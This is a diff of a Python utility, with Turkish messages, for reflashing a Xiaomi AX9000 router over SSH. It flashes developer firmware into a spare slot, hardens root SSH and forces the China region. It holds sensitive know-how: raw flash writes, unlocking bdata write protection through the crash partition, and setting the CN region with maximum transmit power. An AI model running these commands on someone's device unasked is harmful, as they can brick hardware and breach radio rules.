+        if not ssh:
+            print(c_red(f"[HATA] {ssh_err}"))
+            return False
+        print(c_green("[+] Sifreli SSH oturumu acildi."))
+
+        try:
+            ok_model, model_val = verify_ra70_model(ssh)
+            if not ok_model:
+                print(c_red(f"\n[HATA] Bu cihaz Xiaomi AX9000 (RA70) degil! Tespit: '{model_val}'"))
+                return False
+            print(c_green(f"[+] Donanim Modeli Dogrulandi: Xiaomi AX9000 ({model_val})"))
+
+            # Adim 3: NVRAM + BData metin VE ham bdata ikili yedegi (PC'ye SHA-256 dogrulamali)
+            backup_folder = get_backup_dir()
+            ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+            print(c_cyan("[3/7] NVRAM, BData ve ham bdata (/dev/mtd) yedekleri PC'ye indiriliyor..."))
+            nvram_data, _ = ssh.exec_cmd("nvram show", timeout=10)
+            bdata_data, _ = ssh.exec_cmd("bdata show", timeout=10)
+
+            nvram_path = os.path.join(backup_folder, f"nvram_yedek_{ts}.txt")
+            bdata_path = os.path.join(backup_folder, f"bdata_yedek_{ts}.txt")
+            with open(nvram_path, "w", encoding="utf-8") as f:
+                f.write(nvram_data)
+            with open(bdata_path, "w", encoding="utf-8") as f:
+                f.write(bdata_data)
+
+            if os.path.getsize(nvram_path) < 100 or os.path.getsize(bdata_path) < 10:
+                print(c_red("[HATA] NVRAM/BData metin yedekleri duzgun kaydedilemedi!"))
+                return False
+
+            mtd_out, _ = ssh.exec_cmd("cat /proc/mtd", timeout=5)
+            m_bdata = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"bdata"', mtd_out)
+            if m_bdata:
+                bdata_mtd = m_bdata.group(1)
+                ssh.exec_cmd(
+                    f"[ -f /data/bdata_backup_original.bin ] || dd if=/dev/{bdata_mtd} of=/data/bdata_backup_original.bin bs=4096 2>/dev/null",
+                    timeout=10,
+                )
+                raw_local = os.path.join(backup_folder, f"bdata_ham_yedek_{ts}.bin")
+                ok_dl, dl_info = download_router_file_verified(ssh, "/data/bdata_backup_original.bin", raw_local)
+                if not ok_dl:
+                    print(c_red(f"[HATA] Ham bdata yedegi PC'ye dogrulanarak indirilemedi: {dl_info}"))
+                    return False
+                print(c_green(f"[+] Ham BData yedegi PC'ye indirildi ve SHA-256 dogrulandi: {raw_local}"))
+
+            print(c_green(f"[+] Metin yedekleri kaydedildi: {nvram_path}, {bdata_path}"))
+
+            # Dinamik MTD & aktif yuva tespiti
+            m_rootfs0 = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"rootfs"', mtd_out)
+            m_rootfs1 = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"rootfs_1"', mtd_out)
+            if not m_rootfs0 or not m_rootfs1:
+                print(c_red("[HATA] /proc/mtd icinde 'rootfs' ve 'rootfs_1' tespit edilemedi!"))
+                return False
+
+            cmdline, _ = ssh.exec_cmd("cat /proc/cmdline", timeout=5)
+            has_rootfs1 = bool(re.search(r"\bubi\.mtd=rootfs_1\b", cmdline))
+            has_rootfs0 = bool(re.search(r"\bubi\.mtd=rootfs\b(?!_)", cmdline))
+
+            if has_rootfs1 and not has_rootfs0:
+                active_slot, target_slot, target_mtd = 1, 0, m_rootfs0.group(1)
+                slot_name = f"1. Yuva (rootfs / {target_mtd})"
+            elif has_rootfs0 and not has_rootfs1:
+                active_slot, target_slot, target_mtd = 0, 1, m_rootfs1.group(1)
+                slot_name = f"2. Yuva (rootfs_1 / {target_mtd})"
+            else:
+                print(c_red("[HATA] Aktif yuva /proc/cmdline uzerinden guvenli sekilde tespit edilemedi!"))
+                return False
+
+            print(c_green(f"[+] Aktif Yuva: {active_slot} | Hedef Bos Yuva: {slot_name}"))
+
+            # Adim 4: Yalnizca yerel LAN arayuzune bagli HTTP sunucusuyla aktarim
+            local_ip = get_local_lan_ip(ip)
+            server = SingleFileServer(payload_path, bind_ip=local_ip, port=8998)
+            server.start()
+            print(c_cyan(f"\n[4/7] Imaj yerel LAN sunucusundan ({local_ip}:{server.port}) modeme aktariliyor..."))
+            try:
+                dl_cmd = (
+                    f"curl -fsS --connect-timeout 10 http://{local_ip}:{server.port}/root_1.0.140.ubi -o /tmp/root_1.0.140.ubi || "
+                    f"wget -q -O /tmp/root_1.0.140.ubi http://{local_ip}:{server.port}/root_1.0.140.ubi"
+                )
+                dl_out, dl_rc = ssh.exec_cmd(dl_cmd, timeout=90)
+            finally:
+                server.stop()
+
+            if dl_rc != 0:
+                print(c_red(f"[HATA] Imaj modeme indirilemedi (kod: {dl_rc})."))
+                print(c_yellow("  Ipucu: Windows Guvenlik Duvari gecici 8998 portunu engelliyor olabilir."))
+                if dl_out.strip():
+                    print(c_red(f"  Detay: {dl_out.strip()[-200:]}"))
+                ssh.exec_cmd("rm -f /tmp/root_1.0.140.ubi", timeout=5)
+                return False
+
+            print(c_cyan("[-] Modemdeki imaj SHA-256 ile dogrulaniyor..."))
+            router_sha = router_file_sha256(ssh, "/tmp/root_1.0.140.ubi")
+            if router_sha != EXPECTED_UBI_SHA256:
+                print(c_red(f"[HATA] Modemdeki dosya SHA-256 uyumsuz! ({router_sha} != {EXPECTED_UBI_SHA256})"))
+                ssh.exec_cmd("rm -f /tmp/root_1.0.140.ubi", timeout=5)
+                return False
+            print(c_green("[+] Modemdeki imaj SHA-256 %100 dogrulandi!"))
+
+            # Adim 5: Bos yuvaya ubiformat + ubinfo -a donanim geri okuma dogrulamasi
+            print(c_yellow(f"\n[5/7] {target_mtd} formatlaniyor ve 1.0.140 yaziliyor (30-45 sn)..."))
+            flash_res, exit_code = ssh.exec_cmd(
+                f"ubiformat /dev/{target_mtd} -y -f /tmp/root_1.0.140.ubi", timeout=180
+            )
+            if exit_code != 0 or "error" in flash_res.lower() or "flashing eraseblock" not in flash_res.lower():
+                print(c_red(f"[KRITIK HATA] ubiformat basarisiz (kod: {exit_code}). Aktif yuva KORUNDU."))
+                print(c_red(flash_res.strip()[-300:]))
+                ssh.exec_cmd("rm -f /tmp/root_1.0.140.ubi", timeout=5)
+                return False
+
+            mtd_num = target_mtd.replace("mtd", "")
+            print(c_cyan(f"[-] {target_mtd} NAND geri okuma dogrulamasi (ubiattach + ubinfo -a)..."))
+            ssh.exec_cmd(f"ubidetach -m {mtd_num} 2>/dev/null || true", timeout=5)
+            attach_res, attach_rc = ssh.exec_cmd(f"ubiattach -m {mtd_num} -d 2 2>&1", timeout=15)
+            ubinfo_res, _ = ssh.exec_cmd("ubinfo -a /dev/ubi2 2>&1", timeout=10)
+
+            vol_count, vol_map = parse_ubinfo_volumes(ubinfo_res)
+            if attach_rc != 0 or vol_count < 2 or "kernel" not in vol_map or "ubi_rootfs" not in vol_map:
+                ssh.exec_cmd(f"ubidetach -m {mtd_num} 2>/dev/null || true", timeout=10)
+                print(c_red("[KRITIK HATA] UBI dogrulamasi basarisiz! Yuva degistirme IPTAL EDILDI."))
+                print(c_red(f"{attach_res}\n{ubinfo_res}"))
+                ssh.exec_cmd("rm -f /tmp/root_1.0.140.ubi", timeout=5)
+                return False
+            rootfs_vol_id = vol_map["ubi_rootfs"]
+            print(c_green(f"[+] {target_mtd} UBI ({vol_count} hacim: kernel + ubi_rootfs[vol={rootfs_vol_id}]) dogrulandi!"))
+
+            # Adim 6: Yeni 1.0.140 rootfs'ten tertemiz /data/etc hazirla (SSH koru, Global dnsmasq artigini sifirla!)
+            print(c_cyan("[6/7] Yeni 1.0.140 icin temiz /data/etc ve SSH kaliciligi hazirlaniyor..."))
+            prep_cmd = build_prepare_clean_etc_cmd(rootfs_vol_id, active_slot, target_slot)
+            prep_out, prep_rc = ssh.exec_cmd(prep_cmd, timeout=45)
+            ssh.exec_cmd(f"ubidetach -m {mtd_num} 2>/dev/null || true", timeout=10)
+
+            if prep_rc != 0 or "CLEAN_CN_ETC_READY=1" not in prep_out:
+                print(c_red("[KRITIK HATA] Temiz /data/etc hazirlanamadi; kilitlenmeyi onlemek icin yuva degistirme IPTAL EDILDI."))
+                print(c_red(prep_out.strip()[-300:]))
+                ssh.exec_cmd("rm -f /tmp/root_1.0.140.ubi", timeout=5)
+                return False
+            print(c_green("[+] Temiz 1.0.140 /data/etc hazirlandi (eski Global ayarlar /data/etc_bak'ta, root SSH korundu)."))
+
+            # Adim 7: NVRAM ayarlari (flag_format_overlay=0, atf=1, telnet_en=0, ssh_en=1) ve reboot
+            print(c_cyan("[7/7] atf=1 ve NVRAM acilis ayarlari yaziliyor..."))
+            nvram_script = (
+                "nvram set atf=1 && "
+                "nvram set boot_wait=on && "
+                "nvram set bootdelay=3 && "
+                "nvram set uart_en=1 && "
+                "nvram set telnet_en=0 && "
+                "nvram set ssh_en=1 && "
+                "nvram set CountryCode=CN && "
+                f"nvram set flag_boot_rootfs={target_slot} && "
+                f"nvram set flag_last_success={target_slot} && "
+                "nvram set flag_boot_success=1 && "
+                "nvram set flag_try_sys1_failed=0 && "
+                "nvram set flag_try_sys2_failed=0 && "
+                "nvram set flag_format_overlay=0 && "
+                "nvram set flag_ota_reboot=0 && "
+                "nvram commit && "
+                "rm -f /tmp/root_1.0.140.ubi && sync; sync"
+            )
+            nv_out, nv_rc = ssh.exec_cmd(nvram_script, timeout=15)
+            if nv_rc != 0:
+                print(c_red(f"[HATA] NVRAM yazimi basarisiz! Cikti: {nv_out.strip()}"))
+                return False
+
+            print(c_cyan("[-] Modem yeniden baslatiliyor..."))
+            ssh.exec_cmd("reboot", timeout=5)
+        finally:
+            ssh.close()
+
+        print(c_yellow("[-] Acilis bekleniyor (1-3 dk, on LED maviye donene kadar dokunmayin)..."))
+        time.sleep(25)
+        reboot_success = False
+        verified_rom = "Bilinmiyor"
+        start_wait = time.time()
+        while time.time() - start_wait < 240:
+            elapsed = int(time.time() - start_wait)
+            sys.stdout.write(f"\r[-] Modem bekleniyor ({elapsed} sn)... ")
+            sys.stdout.flush()
+            time.sleep(4)
+            ri = XiaomiRouterInfo(ip)
+            if ri.detect(timeout=3):
+                verified_rom = ri.info.get("rom_version", "Bilinmiyor")
+                reboot_success = True
+                break
+
+        print()
+        ssh_ready = test_port(ip, 22, timeout=3)
+        if reboot_success and "1.0.140" in verified_rom:
+            print(c_bold(c_green("\n[+] BASARILI! Modem Cin Gelistirici 1.0.140 Dev ile acildi!")))
+            print(c_green(f"    Aktif Surum : {verified_rom} | Web Panel: http://{ip}"))
+            print(f"    SSH (22)    : {c_green('ACIK (Mevcut root sifrenizle hazir)') if ssh_ready else c_yellow('HENUZ ACILMADI - 20 sn bekleyip [5] ile kontrol edin')}")
+            print(c_yellow("    Sonraki adim: Ilk Wi-Fi kurulumunu yapin, ardindan sirasiyla [2], [3] ve [4] adimlarini calistirin."))
+        elif reboot_success:
+            print(c_red(f"\n[UYARI] Modem farkli bir surumle acildi: {verified_rom} (Beklenen: 1.0.140)"))
+        else:
+            print(c_yellow(f"\n[!] Zaman asimi: On LED maviye donunce http://{ip} adresini kontrol edin."))
+        return True
+    finally:
+        if cleanup_path and os.path.exists(cleanup_path):
+            try:
+                os.remove(cleanup_path)
+            except OSError:
+                pass
+
+
+# --- [2] GUCLU ROOT SSH SIFRESI + ACILIS KALICILIGI + TELNET KAPAMA ---
+def do_setup_ssh(ip, current_root_pass):
+    print("\n" + "=" * 70)
+    print(c_bold("   KALICI & GUVENLI ROOT SSH (GUCLU SIFRE + TELNET KAPAMA)"))
+    print("=" * 70)
+
+    ssh, err = connect_ssh_session(ip, current_root_pass)
+    if not ssh:
         print(c_red(f"[HATA] {err}"))
         return False
 
-    ok_model, model_val = _verify_ra70_model(tn)
-    if not ok_model:
-        print(c_red(f"[HATA] Bu cihaz Xiaomi AX9000 (RA70) degil! ({model_val})"))
-        tn.close()
-        return False
-    print(c_green(f"[+] Donanim dogrulandi: Xiaomi AX9000 ({model_val})"))
+    try:
+        ok_model, model_val = verify_ra70_model(ssh)
+        if not ok_model:
+            print(c_red(f"[HATA] Bu cihaz Xiaomi AX9000 (RA70) degil! ({model_val})"))
+            return False
 
-    # Backup BData text to PC Yedekler/
-    backup_folder = os.path.join(os.path.dirname(os.path.abspath(sys.argv[0])), "Yedekler")
-    os.makedirs(backup_folder, exist_ok=True)
-    ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
-    bdata_txt = tn.exec_cmd("bdata show", timeout=8)
-    bdata_txt_path = os.path.join(backup_folder, f"bdata_cn_oncesi_{ts}.txt")
-    with open(bdata_txt_path, "w", encoding="utf-8") as f:
-        f.write(bdata_txt)
-    print(c_green(f"[+] BData metin yedegi PC'ye kaydedildi: {bdata_txt_path}"))
+        ans_pwd = input(c_bold("Yeni guclu bir root SSH sifresi belirlemek istiyor musunuz? [E/H, Onerilen: E]: ")).strip().lower()
+        if ans_pwd in ("", "e", "evet", "y", "yes"):
+            while True:
+                new_pwd = getpass.getpass("Yeni Root Sifresi (en az 8 karakter): ")
+                ok_p, msg_p = validate_strong_password(new_pwd)
+                if not ok_p:
+                    print(c_red(f"[!] {msg_p}"))
+                    continue
+                new_pwd2 = getpass.getpass("Yeni Root Sifresi (tekrar): ")
+                if new_pwd != new_pwd2:
+                    print(c_red("[!] Sifreler eslesmiyor, tekrar deneyin."))
+                    continue
+                break
 
-    # Step 1: Clean all software EU/RU MiWiFi cloud configs + Mi Home bind fix -> Pure CN
-    print(c_cyan("\n[1/2] Yazilim tarafindaki tum EU/RU bulut ayarlari & Mi Home baglantisi onariliyor..."))
-    cn_cfg_cmds = [
-        "uci set miwifi.server.API='api.miwifi.com'",
-        "uci set miwifi.server.S='s.miwifi.com'",
-        "uci set miwifi.server.APP='app.miwifi.com'",
-        "uci set miwifi.server.STUN='stun.miwifi.com'",
-        "uci set miwifi.server.BROKER='broker.miwifi.com'",
-        "uci commit miwifi",
-        "printf \"config miwifi 'server'\\n\\toption CountryCode CN\\n\" > /etc/config/miwifi_host_mapping",
-        "uci set server_mapping.dftlocation.location='CN' 2>/dev/null; uci commit server_mapping 2>/dev/null || true",
-        "sed -i 's/eu\\.api\\.miwifi\\.com/api.miwifi.com/g' /etc/config/wifishare 2>/dev/null || true",
-        "uci set bind.info.status='0' 2>/dev/null; uci set bind.info.record='0' 2>/dev/null; uci set bind.info.remoteID='' 2>/dev/null; uci commit bind 2>/dev/null || true",
-        "uci set xiaoqiang.common.PRIVACY='1' 2>/dev/null; uci commit xiaoqiang 2>/dev/null || true",
-        "grep -q 'miwifi.com' /etc/hosts || echo '192.168.31.1 miwifi.com router.miwifi.com' >> /etc/hosts",
-        "nvram set CountryCode=CN; nvram set atf=1; nvram set boot_wait=on; nvram set ssh_en=1; nvram set telnet_en=1; nvram set uart_en=1; nvram commit",
-        "iw reg set CN 2>/dev/null || true",
-        "for w in wifi0 wifi1 wifi2 wifi3; do uci set wireless.${w}.country='CN' 2>/dev/null; uci set wireless.${w}.txpwr='max' 2>/dev/null; done; uci commit wireless",
-        "/etc/init.d/dnsmasq reload >/dev/null 2>&1 || true",
-        "/etc/init.d/messagingagent.sh restart >/dev/null 2>&1 || true",
-        "/etc/init.d/miwifi-discovery restart >/dev/null 2>&1 || true",
-        "[ -x /etc/init.d/xq_info_sync_mqtt ] && /etc/init.d/xq_info_sync_mqtt restart >/dev/null 2>&1 || true",
-    ]
-    for cmd in cn_cfg_cmds:
-        tn.exec_cmd(cmd, timeout=6)
-    print(c_green("[+] Tum MiWiFi bulut dosyalari, Mi Home bind durumu, radyo gucu ve NVRAM %100 Saf CN yapildi!"))
+            q_pwd = sh_quote(new_pwd)
+            out_p, rc_p = ssh.exec_cmd(f"printf '%s\\n%s\\n' {q_pwd} {q_pwd} | passwd root", timeout=10)
+            if rc_p != 0:
+                print(c_red(f"[HATA] Root sifresi guncellenemedi: {out_p.strip()}"))
+                return False
+            print(c_green("[+] Root SSH sifresi guclu sifre ile guncellendi."))
 
-    # Step 2: Check raw bdata flash partition
-    mtd_out = tn.exec_cmd("cat /proc/mtd", timeout=5)
-    m_bdata = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"bdata"', mtd_out)
-    m_crash = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"crash"', mtd_out)
-    if not m_bdata:
-        print(c_yellow("[!] bdata MTD bolumu bulunamadi, sadece yazilim CN temizligi uygulandi."))
-        _print_mihome_tips()
-        tn.close()
+        print(c_cyan("[-] Acilis tabanli kalici SSH (/etc/rc.local) kuruluyor ve Telnet kapatiliyor..."))
+        out_rc, rc = ssh.exec_cmd(build_ssh_persist_rc_local_cmd(), timeout=15)
+        if rc != 0:
+            print(c_red(f"[HATA] SSH kalicilik betigi uygulanamadi: {out_rc.strip()}"))
+            return False
+
+        p22 = test_port(ip, 22, timeout=3)
+        p23 = test_port(ip, 23, timeout=2)
+        print(c_green("[+] Eski 1 dakikalik cron (varsa) temizlendi; acilista tek sefer calisan kalici SSH kuruldu."))
+        print(f"    SSH (Port 22)    : {c_green('ACIK') if p22 else c_red('KAPALI')}")
+        print(f"    Telnet (Port 23) : {c_green('KAPALI (Guvenli)') if not p23 else c_yellow('ACIK - reboot sonrasi kapanir')}")
         return True
+    finally:
+        ssh.close()
 
-    bdata_mtd = m_bdata.group(1)
-    # Save one-time raw binary backup on persistent /data partition
-    tn.exec_cmd(f"[ -f /data/bdata_backup_original.bin ] || dd if=/dev/{bdata_mtd} of=/data/bdata_backup_original.bin bs=4096 2>/dev/null", timeout=8)
-    print(c_green(f"[+] Ham donanim bdata yedegi modemde koruma altina alindi: /data/bdata_backup_original.bin"))
 
-    raw_cc = tn.exec_cmd(f"strings /dev/{bdata_mtd} 2>/dev/null | grep CountryCode", timeout=5)
-    if "CountryCode=CN" in raw_cc:
-        print(c_green(f"\n[2/2] Donanim bdata (/dev/{bdata_mtd}) ZATEN kalici olarak CountryCode=CN!"))
-        _print_mihome_tips()
-        tn.close()
-        return True
+# --- [3] SAF CN + XIAOMI HOME & KALICI DONANIM BDATA (EU -> CN) ---
+def do_pure_cn_conversion(ip, root_pass):
+    print("\n" + "=" * 70)
+    print(c_bold("   SAF CN + XIAOMI HOME ONARIMI & KALICI DONANIM BDATA (EU -> CN)"))
+    print("=" * 70)
+    print(c_yellow("[BILGI] Bu islem MiWiFi bulut uclarini Cin (api.miwifi.com) yapar ve"))
+    print(c_yellow("        Xiaomi Home eslestirmesi icin PRIVACY='1' acar."))
 
-    print(c_yellow(f"\n[2/2] Donanim bdata (/dev/{bdata_mtd}) icinde halen EU/Global gorunuyor."))
-    print(c_yellow("      Xiaomi Home'un cihazi tam CN tanimasi icin bdata bolumu de CN yapilmalidir."))
-    print(c_yellow("      Bu islem icin modem 2 kez yeniden baslatilacaktir."))
-    print(c_yellow("      (Bootloader boot_wait=on, atf=1, ssh_en=1, uart_en=1 kesinlikle korunur.)"))
-    ans = input(c_bold("Donanim bdata bolumunu de kalici CountryCode=CN yapmak istiyor musunuz? [E/H]: ")).strip().lower()
-    if ans not in ['e', 'evet', 'y', 'yes']:
-        print(c_green("[+] Yazilim CN & Mi Home temizligi tamamlandi, donanim bdata degistirilmedi."))
-        _print_mihome_tips()
-        tn.close()
-        return True
-
-    if not m_crash:
-        print(c_red("[HATA] crash MTD bolumu bulunamadi, bdata yazma korumasi acilamadi."))
-        tn.close()
+    ssh, err = connect_ssh_session(ip, root_pass)
+    if not ssh:
+        print(c_red(f"[HATA] {err}"))
         return False
 
-    print(c_cyan("[-] bdata yazma korumasi gecici olarak aciliyor (crash) ve modem yeniden baslatiliyor..."))
-    tn.exec_cmd("printf '\\xA5\\x5A\\x00\\x00' > /tmp/crash_unlock.bin && mtd write /tmp/crash_unlock.bin crash && sync", timeout=15)
-    tn.write("reboot\r\n")
-    time.sleep(1)
-    tn.close()
+    try:
+        ok_model, model_val = verify_ra70_model(ssh)
+        if not ok_model:
+            print(c_red(f"[HATA] Bu cihaz Xiaomi AX9000 (RA70) degil! ({model_val})"))
+            return False
+        print(c_green(f"[+] Donanim dogrulandi: Xiaomi AX9000 ({model_val})"))
 
-    # Wait for first reboot
+        backup_folder = get_backup_dir()
+        ts = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+        bdata_txt, _ = ssh.exec_cmd("bdata show", timeout=8)
+        bdata_txt_path = os.path.join(backup_folder, f"bdata_cn_oncesi_{ts}.txt")
+        with open(bdata_txt_path, "w", encoding="utf-8") as f:
+            f.write(bdata_txt)
+        print(c_green(f"[+] BData metin yedegi PC'ye kaydedildi: {bdata_txt_path}"))
+
+        # 1. Yazilim Saf CN & Xiaomi Home onarimi
+        print(c_cyan("\n[1/2] Yazilim tarafindaki EU/RU bulut ayarlari & Mi Home baglantisi onariliyor..."))
+        cn_cfg_cmds = [
+            "uci set miwifi.server.API='api.miwifi.com'",
+            "uci set miwifi.server.S='s.miwifi.com'",
+            "uci set miwifi.server.APP='app.miwifi.com'",
+            "uci set miwifi.server.STUN='stun.miwifi.com'",
+            "uci set miwifi.server.BROKER='broker.miwifi.com'",
+            "uci commit miwifi",
+            "printf \"config miwifi 'server'\\n\\toption CountryCode CN\\n\" > /etc/config/miwifi_host_mapping",
+            "uci set server_mapping.dftlocation.location='CN' 2>/dev/null; uci commit server_mapping 2>/dev/null || true",
+            "sed -i 's/eu\\.api\\.miwifi\\.com/api.miwifi.com/g' /etc/config/wifishare 2>/dev/null || true",
+            "uci set bind.info.status='0' 2>/dev/null; uci set bind.info.record='0' 2>/dev/null; uci set bind.info.remoteID='' 2>/dev/null; uci commit bind 2>/dev/null || true",
+            "uci set xiaoqiang.common.PRIVACY='1' 2>/dev/null; uci commit xiaoqiang 2>/dev/null || true",
+            "grep -q 'miwifi.com' /etc/hosts || echo '192.168.31.1 miwifi.com router.miwifi.com' >> /etc/hosts",
+            "nvram set CountryCode=CN; nvram set atf=1; nvram set boot_wait=on; nvram set ssh_en=1; nvram set telnet_en=0; nvram set uart_en=1; nvram commit",
+            "iw reg set CN 2>/dev/null || true",
+            "for w in wifi0 wifi1 wifi2 wifi3; do uci set wireless.${w}.country='CN' 2>/dev/null; uci set wireless.${w}.txpwr='max' 2>/dev/null; done; uci commit wireless",
+            "/etc/init.d/dnsmasq reload >/dev/null 2>&1 || true",
+            "/etc/init.d/messagingagent.sh restart >/dev/null 2>&1 || true",
+            "/etc/init.d/miwifi-discovery restart >/dev/null 2>&1 || true",
+            "[ -x /etc/init.d/xq_info_sync_mqtt ] && /etc/init.d/xq_info_sync_mqtt restart >/dev/null 2>&1 || true",
+        ]
+        for cmd in cn_cfg_cmds:
+            ssh.exec_cmd(cmd, timeout=8)
+        print(c_green("[+] Yazilim CN temizligi ve Mi Home onarimi tamamlandi."))
+
+        # 2. Donanim bdata ham yedegi (PC + Modem SHA-256 dogrulamali)
+        mtd_out, _ = ssh.exec_cmd("cat /proc/mtd", timeout=5)
+        m_bdata = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"bdata"', mtd_out)
+        m_crash = re.search(r'(mtd\d+):\s+[0-9a-fA-F]+\s+[0-9a-fA-F]+\s+"crash"', mtd_out)
+        if not m_bdata:
+            print(c_yellow("[!] bdata MTD bolumu bulunamadi, sadece yazilim CN uygulandi."))
+            print_mihome_tips()
+            return True
+
+        bdata_mtd = m_bdata.group(1)
+        ssh.exec_cmd(
+            f"[ -f /data/bdata_backup_original.bin ] || dd if=/dev/{bdata_mtd} of=/data/bdata_backup_original.bin bs=4096 2>/dev/null",
+            timeout=10,
+        )
+        raw_local = os.path.join(backup_folder, f"bdata_backup_original_{ts}.bin")
+        ok_dl, dl_info = download_router_file_verified(ssh, "/data/bdata_backup_original.bin", raw_local)
+        if not ok_dl:
+            print(c_red(f"[HATA] Ham bdata yedegi PC'ye dogrulanarak indirilemedi: {dl_info}"))
+            print(c_yellow("Guvenlik geregi donanim bdata yazimi IPTAL EDILDI."))
+            return False
+        print(c_green(f"[+] Ham bdata yedegi PC'ye indirildi (SHA-256: {dl_info}): {raw_local}"))
+
+        raw_cc, _ = ssh.exec_cmd(f"strings /dev/{bdata_mtd} 2>/dev/null | grep CountryCode", timeout=5)
+        if "CountryCode=CN" in raw_cc:
+            print(c_green(f"\n[2/2] Donanim bdata (/dev/{bdata_mtd}) ZATEN kalici CountryCode=CN."))
+            print_mihome_tips()
+            return True
+
+        print(c_yellow(f"\n[2/2] Donanim bdata (/dev/{bdata_mtd}) halen EU/Global gorunuyor."))
+        print(c_yellow("      Bu islem 2 kez yeniden baslatma gerektirir. Elektrik kesilmemelidir!"))
+        ans = input(c_bold("Donanim bdata bolumunu kalici CountryCode=CN yapmak istiyor musunuz? [E/H]: ")).strip().lower()
+        if ans not in ("e", "evet", "y", "yes"):
+            print(c_green("[+] Yalnizca yazilim CN uygulandi, donanim bdata degistirilmedi."))
+            print_mihome_tips()
+            return True
+
+        if not m_crash:
+            print(c_red("[HATA] crash MTD bolumu bulunamadi."))
+            return False
+
+        print(c_cyan("[-] bdata yazma izni gecici aciliyor (crash) ve 1. yeniden baslatma yapiliyor..."))
+        _, rc_w = ssh.exec_cmd(
+            "printf '\\xA5\\x5A\\x00\\x00' > /tmp/crash_unlock.bin && mtd write /tmp/crash_unlock.bin crash && rm -f /tmp/crash_unlock.bin && sync",
+            timeout=15,
+        )
+        if rc_w != 0:
+            print(c_red("[HATA] crash bolumu yazilamadi, islem durduruldu."))
+            return False
+        ssh.exec_cmd("reboot", timeout=5)
+    finally:
+        ssh.close()
+
     print(c_yellow("[-] 1. yeniden baslatma bekleniyor (~45-60 sn)..."))
     time.sleep(20)
     online = False
     for _ in range(40):
         time.sleep(3)
-        if test_port(ip, 23, timeout=2) or test_port(ip, 80, timeout=2):
-            time.sleep(8)
+        if test_port(ip, 22, timeout=2):
+            time.sleep(5)
             online = True
             break
     if not online:
-        print(c_red("[HATA] Modem 1. yeniden baslatma sonrasi zaman asimina ugradi."))
+        print(c_red("[HATA] 1. reboot sonrasi SSH (22) erisilemedi."))
         return False
 
-    # Reconnect and commit CountryCode=CN to unlocked bdata
-    tn2, err2 = _connect_telnet_session(ip, web_pass, root_pass)
-    if not tn2:
-        print(c_red(f"[HATA] 1. reboot sonrasi baglanilamadi: {err2}"))
+    ssh2, err2 = connect_ssh_session(ip, root_pass)
+    if not ssh2:
+        print(c_red(f"[HATA] 1. reboot sonrasi SSH baglantisi kurulamadi: {err2}"))
         return False
 
-    flags = tn2.exec_cmd(f"cat /sys/class/mtd/{bdata_mtd}/flags 2>/dev/null", timeout=5)
-    flag_val = [l.strip() for l in flags.splitlines() if l.strip() and 'cat ' not in l and not l.startswith('#')]
-    print(c_cyan(f"[-] {bdata_mtd} yazma bayragi: {flag_val[-1] if flag_val else '?'}"))
-    tn2.exec_cmd("bdata set CountryCode=CN && bdata set boot_wait=on && bdata set ssh_en=1 && bdata set telnet_en=1 && bdata set uart_en=1 && bdata commit", timeout=10)
-    verify_raw = tn2.exec_cmd(f"strings /dev/{bdata_mtd} 2>/dev/null | grep CountryCode", timeout=5)
-    if "CountryCode=CN" not in verify_raw:
-        print(c_red(f"[HATA] Ham flasta CountryCode=CN dogrulanamadi! Cikti: {verify_raw.strip()}"))
-        tn2.exec_cmd("mtd erase crash && sync", timeout=15)
-        tn2.close()
-        return False
+    try:
+        out_c, rc_c = ssh2.exec_cmd(
+            "bdata set CountryCode=CN && bdata set boot_wait=on && bdata set ssh_en=1 && "
+            "bdata set telnet_en=0 && bdata set uart_en=1 && bdata commit",
+            timeout=10,
+        )
+        verify_raw, _ = ssh2.exec_cmd(f"strings /dev/{bdata_mtd} 2>/dev/null | grep CountryCode", timeout=5)
+        if rc_c != 0 or "CountryCode=CN" not in verify_raw:
+            print(c_red(f"[HATA] Ham flasta CountryCode=CN dogrulanamadi! ({out_c.strip()} / {verify_raw.strip()})"))
+            ssh2.exec_cmd("mtd erase crash && sync", timeout=15)
+            return False
 
-    print(c_green(f"[+] Ham flas (/dev/{bdata_mtd}) CRC32 ile dogrulandi: CountryCode=CN!"))
-    print(c_cyan("[-] crash bolumu temizleniyor (bdata yazma korumasi geri kapatiliyor) ve son reboot baslatiliyor..."))
-    tn2.exec_cmd("mtd erase crash && sync", timeout=15)
-    tn2.write("reboot\r\n")
-    time.sleep(1)
-    tn2.close()
+        print(c_green(f"[+] Ham flas (/dev/{bdata_mtd}) dogrulandi: CountryCode=CN (telnet_en=0)."))
+        print(c_cyan("[-] crash temizleniyor (bdata yazma korumasi geri kilitleniyor) ve son reboot baslatiliyor..."))
+        ssh2.exec_cmd("mtd erase crash && sync", timeout=15)
+        ssh2.exec_cmd("reboot", timeout=5)
+    finally:
+        ssh2.close()
 
     print(c_yellow("[-] Son yeniden baslatma bekleniyor (~45-60 sn)..."))
     time.sleep(20)
     for _ in range(40):
         time.sleep(3)
         if test_port(ip, 80, timeout=2):
-            print(c_bold(c_green("\n[+] TAMAMLANDI! Modem donanim bdata dahil %100 Saf CN olarak acildi!")))
-            print(c_green("[+] Bootloader (boot_wait=on), atf=1, ssh_en=1 ve telnet_en=1 acik korundu."))
-            _print_mihome_tips()
+            print(c_bold(c_green("\n[+] TAMAMLANDI! Modem donanim bdata dahil Saf CN olarak acildi!")))
+            print_mihome_tips()
             return True
 
-    print(c_yellow("[!] Modem acilisi uzadi, on LED maviye donunce http://192.168.31.1 adresinden kontrol edin."))
-    _print_mihome_tips()
+    print(c_yellow(f"[!] Acilis uzadi, LED maviye donunce http://{ip} adresini kontrol edin."))
+    print_mihome_tips()
     return True
 
-# --- AX9000 STABILITE, USB 3.0 DOCKER WIPE KORUMASI & AG TURBO PAKETI (v2.0) ---
-def do_ax9000_optimizer(ip, web_pass, root_pass="root"):
-    print("\n" + "="*68)
